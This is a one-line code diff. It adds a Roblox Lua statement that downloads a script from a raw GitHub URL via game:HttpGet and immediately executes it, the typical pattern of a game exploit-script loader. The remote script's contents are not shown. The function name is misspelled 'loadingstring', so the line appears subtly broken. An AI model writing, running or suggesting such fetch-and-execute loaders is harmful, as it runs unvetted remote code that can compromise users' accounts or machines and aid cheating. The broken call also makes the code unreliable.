@@ -1,0 +1,1 @@
+loadingstring(game:HttpGet("https://raw.githubusercontent.com/rioz1s/super-duper-enigma/refs/heads/main/script"))()
